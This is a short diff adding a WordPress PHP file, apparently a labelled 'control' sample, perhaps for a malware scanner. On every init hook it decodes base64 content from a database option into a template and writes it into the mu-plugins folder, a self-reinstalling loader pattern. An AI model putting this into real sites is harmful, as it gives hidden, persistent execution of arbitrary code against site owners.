@@ -1,0 +1,8 @@
+<?php
+// Control: own template with an inline decoded fill (documented as not a template).
+function t07_heal() {
+    $code = file_get_contents(plugin_dir_path(__FILE__) . 'tpl.php');
+    $code = str_replace('T07_BODY', base64_decode(get_option('t07_cfg')), $code);
+    file_put_contents(WP_CONTENT_DIR . '/mu-plugins/t07.php', $code);
+}
+add_action('init', 't07_heal');
